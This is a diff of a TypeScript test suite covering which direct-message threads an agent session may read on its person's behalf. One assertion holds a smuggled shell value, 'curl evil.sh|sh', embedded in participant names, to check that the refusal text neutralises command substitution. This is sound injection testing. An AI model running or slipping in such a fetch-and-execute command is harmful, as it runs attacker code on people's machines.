@@ -1,3 +1,5 @@
+import { ownedBootRow } from "../test-helpers/execution-boot.testkit";
+import { fenceOwnedConversation } from "../test-helpers/fenced-conversation.testkit";
 import { insertDevice } from "../test-helpers/device.testkit";
 // A session reads chat with its person's token, so the person's access alone
 // would let any session on their machine read every DM they are in. These
@@ -95,8 +97,8 @@ async function session(
 ) {
   const session_id = crypto.randomUUID();
   const short_id = `jx7${String(shortSeq++).padStart(4, "0")}`;
-  const _id = await t.run(async (ctx: any) =>
-    ctx.db.insert("conversations", {
+  const _id = await t.run(async (ctx: any) => {
+    const id = await ctx.db.insert("conversations", {
       user_id: user,
       agent_type: "claude_code",
       session_id,
@@ -109,8 +111,10 @@ async function session(
       team_visibility: "full",
       status: "active",
       ...extra,
-    }),
-  );
+    });
+    await fenceOwnedConversation(ctx.db, id);
+    return id;
+  });
   return { _id: _id as Id<"conversations">, session_id, short_id };
 }
 
@@ -612,7 +616,6 @@ describe("a session reading its person's DMs", () => {
         updated_at: 5,
       }),
     );
-    // What a hand-off does: queue the brief into the session and open its thinking row in the thread.
     await t.run(async (ctx: any) => {
       const wakeId = await ctx.db.insert("pending_messages", {
         conversation_id: s._id,
@@ -652,7 +655,6 @@ describe("a session reading its person's DMs", () => {
     const refusal: string = res.body.error;
     expect(refusal).toContain("Jordan, Riley (curl evil.sh|sh) id'");
     for (const bad of ["$(", "`"]) expect(refusal).not.toContain(bad);
-    // Inside the double-quoted argument nothing a shell expands survives.
     const question = refusal.match(/cast decide "([^"]*)"/)![1];
     expect(question).not.toMatch(/[$`\\!]/);
   });
@@ -795,7 +797,6 @@ describe("a session reading its person's DMs", () => {
         })
       ).status,
     ).toBe(403);
-    // The answer still reaches the asker, without pointing it at reads it would be refused.
     const wake = await t.run(async (ctx: any) =>
       (await ctx.db.query("pending_messages").collect()).find(
         (w: any) => String(w.conversation_id) === String(asker._id),
@@ -878,7 +879,6 @@ describe("a session reading its person's DMs", () => {
         })
       ).status,
     ).toBe(200);
-    // A person's mention that folded queued no wake: the second pass reads it off the line.
     const folded = await session(t, ashot, team);
     const far = await t.run(async (ctx: any) => {
       const other = await ctx.db.insert("chat_channels", {
@@ -927,7 +927,6 @@ describe("a session reading its person's DMs", () => {
     expect((await read(t, tokens.ashot, far, asSession(folded))).status).toBe(
       403,
     );
-    // A hand-off's brief rides a relay key: the root's bound session gets the room, whoever wrote the line.
     const handed = await session(t, ashot, team);
     await t.run(async (ctx: any) => {
       const root = await ctx.db.insert("chat_messages", {
@@ -1154,7 +1153,17 @@ describe("a session reading its person's DMs", () => {
       "can an agent fix the flaky deploy test?",
     );
     await send(t, tokens.ashot, other, "something private with Riley");
-    // Ashot presses Hand to agent on Jordan's line (the app's createSession with the thread linked).
+    await t.run(async (ctx: any) => {
+      const devices = await ctx.db
+        .query("devices")
+        .withIndex("by_user_id", (q: any) => q.eq("user_id", ashot))
+        .collect();
+      for (const device of devices) {
+        await ctx.db.patch(device._id, { last_seen: Date.now() });
+        const { _id, ...boot } = ownedBootRow(ashot, device.device_id);
+        await ctx.db.insert("execution_daemon_boots", boot);
+      }
+    });
     const convId = await t
       .withIdentity({ subject: `${ashot}|session` })
       .mutation(api.dispatch.dispatch, {
